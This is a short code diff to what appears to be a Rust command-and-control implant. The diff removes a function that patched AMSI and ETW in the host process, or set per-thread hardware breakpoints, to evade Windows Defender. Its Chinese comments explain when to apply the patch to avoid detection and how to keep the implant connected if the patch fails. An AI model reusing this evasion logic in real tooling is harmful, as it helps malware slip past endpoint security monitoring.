@@ -1,6 +1,6 @@
 //! Core agent logic: init handshake and callback loop.
 
-use tracing::{debug, info, warn};
+use tracing::{debug, info};
 
 use std::collections::HashMap;
 use std::time::{Duration, Instant};
@@ -22,9 +22,8 @@ use crate::metadata::{
     os_service_pack, process_ppid, process_tid, username,
 };
 
-use crate::bypass::BypassEngine;
 use crate::coffeeldr::{self, BofOutputQueue};
-use crate::config::{AmsiEtwMode, SpecterConfig};
+use crate::config::SpecterConfig;
 use crate::dispatch::{MemFileStore, PsScriptStore};
 use crate::download::DownloadTracker;
 use crate::ecdh::EcdhSession;
@@ -151,31 +150,6 @@ impl SpecterAgent {
             ecdh_session: None,
             last_task_at: None,
         })
-    }
-
-    /// 注册成功后按配置应用 AMSI / ETW 绕过。
-    ///
-    /// 时机与 Archon 对齐：先完成首次注册，再改宿主进程的 `AmsiScanBuffer` /
-    /// `NtTraceEvent`。启动即加载 `amsi.dll` 更容易被 Defender 注意到。
-    /// 补丁失败只记录警告，不中断主循环——绕过是增强项，不该让植入体失联。
-    fn apply_amsi_etw_bypass(&self) {
-        match self.config.amsi_etw_mode {
-            // 操作员显式关闭，或 profile 没配：不动宿主进程。
-            AmsiEtwMode::None => {}
-            AmsiEtwMode::Patch => {
-                // BypassEngine 只保存“原始字节”用于将来 restore；drop 本身不会
-                // 撤销补丁，因此进程级补丁在整个 agent 生命周期内持续生效。
-                let mut engine = BypassEngine::new();
-                match engine.apply() {
-                    Ok(count) => info!(count, "AMSI/ETW 内存补丁已应用"),
-                    Err(error) => warn!(%error, "AMSI/ETW 内存补丁失败，agent 继续运行"),
-                }
-            }
-            // 硬件断点是线程级方案：不能在启动线程上打点，否则只影响主循环。
-            AmsiEtwMode::Hwbp => {
-                info!("AMSI/ETW 硬件断点模式：将在每次 execute-assembly 时按线程安装");
-            }
-        }
     }
 
     /// Collect metadata about the current host environment.
